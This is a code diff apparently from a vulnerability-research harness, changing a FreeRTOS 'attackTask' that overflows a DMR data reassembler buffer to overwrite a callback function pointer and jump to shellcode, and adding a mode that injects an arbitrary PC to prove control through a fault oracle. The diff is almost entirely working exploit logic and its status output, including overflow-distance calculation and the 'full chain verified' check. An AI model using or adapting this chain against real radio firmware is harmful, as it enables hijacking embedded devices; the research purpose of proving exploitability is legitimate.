@@ -141,6 +141,10 @@ static void dispatchTask(void *a)
     }
 }
 
+/* The attacker-chosen PC for the EPC proof. Any even value works; this matches
+ * the ucos3 bug#1 EPC proof's value so the two runs read 1:1. */
+#define EPC_INJECTED_PC   0x77767574u
+
 static void attackTask(void *a)
 {
     (void)a;
@@ -149,10 +153,21 @@ static void attackTask(void *a)
     uint32_t fnfield = (uint32_t)&g_defcb;              /* g_defcb.fn is at offset 0 */
     uint32_t D       = fnfield - data0;
 
+#if defined(EPC_PROOF) && EPC_PROOF
+    uint32_t pc = EPC_INJECTED_PC;     /* arbitrary attacker PC -> fault oracle proves PC control */
+#else
+    uint32_t pc = (uint32_t)&shellcode; /* valid attacker code -> executes under FreeRTOS */
+#endif
+
     uart_puts("\n[attack] REAL RadioFoundry reassembler, oversized DMR data train\n");
     uart_puts("[attack] &dmrDataRxPacket.data[0] = "); uart_puthex(data0); uart_puts("\n");
     uart_puts("[attack] &g_defcb (target fn-ptr) = "); uart_puthex(fnfield); uart_puts("\n");
-    uart_puts("[attack] &shellcode (payload PC)  = "); uart_puthex((uint32_t)&shellcode); uart_puts("\n");
+    uart_puts("[attack] injected PC (fn-ptr value)= "); uart_puthex(pc);
+#if defined(EPC_PROOF) && EPC_PROOF
+    uart_puts("   (EPC proof: arbitrary attacker-chosen address)\n");
+#else
+    uart_puts("   (&shellcode)\n");
+#endif
     uart_puts("[attack] linear overflow distance D = "); uart_putdec(D);
     uart_puts(" bytes past data[0] -> ~"); uart_putdec(D / DMR_BURST_PAYLOAD_MAX); uart_puts(" blocks\n");
 
@@ -161,16 +176,29 @@ static void attackTask(void *a)
         vTaskSuspend(NULL);
     }
 
-    reasm_attack(D, (uint32_t)&shellcode, 0x00C0FFEEu);
+#if defined(EPC_PROOF) && EPC_PROOF
+    uart_puts("[attack] EPC PROOF: when the dispatch task calls the hijacked fn-ptr, control\n");
+    uart_puts("[attack] transfers to "); uart_puthex(pc); uart_puts(" -> the CPU faults fetching there,\n");
+    uart_puts("[attack] and the fault oracle should report EPC == that exact injected value.\n");
+#endif
+
+    reasm_attack(D, pc, 0x00C0FFEEu);
 
     vTaskDelay(pdMS_TO_TICKS(400));
     uart_puts("\n[attack] after the train: g_defcb.fn = "); uart_puthex((uint32_t)g_defcb.fn);
     uart_puts("  g_defcb.arg = "); uart_puthex(g_defcb.arg); uart_puts("\n");
     vTaskDelay(pdMS_TO_TICKS(200));
+#if defined(EPC_PROOF) && EPC_PROOF
+    /* In EPC mode the dispatch task's call faults and the oracle spins forever,
+     * so this point is normally not reached; printed only if the jump didn't fault. */
+    uart_puts("\n[RESULT] (EPC mode) expected a CPU fault with EPC == "); uart_puthex(EPC_INJECTED_PC);
+    uart_puts(" -- see the fault oracle output above.\n");
+#else
     if (g_pwned)
         uart_puts("\n[RESULT] FULL CHAIN VERIFIED: real reassembler OOB write -> fn-ptr hijack -> attacker code under FreeRTOS.\n");
     else
         uart_puts("\n[RESULT] chain did NOT fire -- see the trace above.\n");
+#endif
     vTaskSuspend(NULL);
 }
 
